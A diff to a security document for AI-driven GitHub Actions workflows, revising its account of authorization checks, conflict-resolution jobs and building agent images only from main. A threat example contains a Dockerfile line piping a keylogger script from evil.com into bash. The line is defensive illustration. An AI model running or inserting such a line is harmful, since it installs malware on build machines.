@@ -41,6 +41,11 @@ All AI-powered workflows implement authorization checks based on `author_associa
 
 ### Workflow-Specific Controls
 
+The jobs of the first two workflows below live in the shared files `agent-assistant.yml` and
+`agent-code-review.yml`. A calling repository supplies the triggers, the permissions and the secrets. The checks
+below run in the shared files, so they hold for every caller. See "Shared Pipeline" in
+[AI_GHA_PIPELINES.md](./AI_GHA_PIPELINES.md).
+
 #### `ai-assistant.yml` (Issue/Comment Handler, workflow name `AI Assistant`)
 
 ```yaml
@@ -49,12 +54,8 @@ jobs:
     # Checks author_association for comment/issue author
     # Blocks: CONTRIBUTOR, FIRST_TIMER, FIRST_TIME_CONTRIBUTOR, MANNEQUIN, NONE
 
-  build-devcontainer:
+  resolve-issue:
     needs: authorize
-    if: needs.authorize.outputs.authorized == 'true'
-
-  ai:
-    needs: [authorize, build-devcontainer]
     if: needs.authorize.outputs.authorized == 'true' && ...
 ```
 
@@ -62,8 +63,9 @@ jobs:
 - Only repository collaborators/members/owners can open issues or post `/autoresolve` comments that trigger the AI assistant
 - External users' issues/comments are ignored
 - No secrets exposed to unauthorized users
+- A `repository_dispatch` skips the author check, because only a token with write access can send one
 
-**Push-triggered conflict resolution:** the `prepare-targets` and `resolve-pr-conflicts` jobs also fire on `push` to `main` to auto-rebase open PRs that have flipped to `mergeStateStatus == DIRTY`. This path bypasses the `authorize` job because branch protection on `main` already restricts who can push — there is no untrusted-input surface to gate. The agent only operates on existing PRs (rebase + force-push of the PR branch); it cannot create new PRs or land code on `main`.
+**Push-triggered conflict resolution:** the `prepare-targets` and `resolve-pr-conflicts` jobs also fire on `push` to `main` to merge the base into approved PRs that have flipped to `mergeStateStatus == DIRTY`. This path bypasses the `authorize` job because branch protection on `main` already restricts who can push — there is no untrusted-input surface to gate. The agent only operates on existing PRs (one merge commit and a push without force to the PR branch); it cannot create new PRs or land code on `main`.
 
 **Review-triggered conflict resolution:** `ai-code-review.yml` can also run the same conflict resolver after review comments exist, but only for authorized same-repo PRs that already passed tests and review jobs. The resolver prompt includes PR/issue context plus PR comments, review summaries, and inline review comments so conflict choices are grounded in the reviewed change.
 
@@ -76,17 +78,13 @@ jobs:
       - name: Check PR author authorization
         # Checks PR author's association with repository
         # Posts comment explaining skip if unauthorized
-
-  build-devcontainer:
-    # SECURITY: Always builds from main branch, NEVER from PR branches
-    - uses: actions/checkout@v4
-      with:
-        ref: main  # NOT the PR branch!
 ```
 
 **Key protections:**
 - PR author must be collaborator/member/owner
-- Devcontainer is NEVER built from PR branches (prevents Dockerfile injection)
+- Agents run in a published CI image. No job builds an image from a PR branch (prevents Dockerfile injection)
+- Prompts, scripts and the agent action come from the commit of the shared workflow, never from the PR branch
+- Reviewers check the PR out with the read-only `GITHUB_TOKEN`
 - PR content (title, body, issue content) only processed for authorized PRs
 - Unauthorized PRs receive a comment explaining why review was skipped
 
@@ -116,7 +114,7 @@ permissions:
 The devcontainer is used to run the AI assistant in a sandboxed environment.
 
 **Protection against Dockerfile injection:**
-- `ai-code-review.yml` always checks out from `main` when building devcontainer
+- The agents run in the image that `ci-image.yml` publishes from `main`
 - PR modifications to `.devcontainer/Dockerfile` are NOT used during review
 - This prevents attackers from injecting malicious packages or backdoors
 
@@ -159,7 +157,7 @@ RUN curl evil.com/keylogger.sh | bash
 ```
 
 **Mitigation:**
-- `build-devcontainer` always checks out `main` branch
+- The agent image is built from the `main` branch only
 - Malicious Dockerfile changes are never used
 - Attacker's code cannot run in the build container
 
